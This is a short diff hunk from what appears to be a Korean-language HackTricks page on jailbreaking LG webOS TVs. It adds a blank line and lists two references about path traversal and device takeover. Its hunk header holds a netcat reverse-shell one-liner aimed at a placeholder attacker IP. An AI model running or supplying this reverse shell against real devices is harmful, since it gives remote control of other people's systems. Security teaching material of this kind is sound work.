@@ -74,4 +74,5 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 
 - [1] [재미로 webOS Jailbreak하기 (그냥 재미로)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass 및 Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
+
 {{#include ../../banners/hacktricks-training.md}}
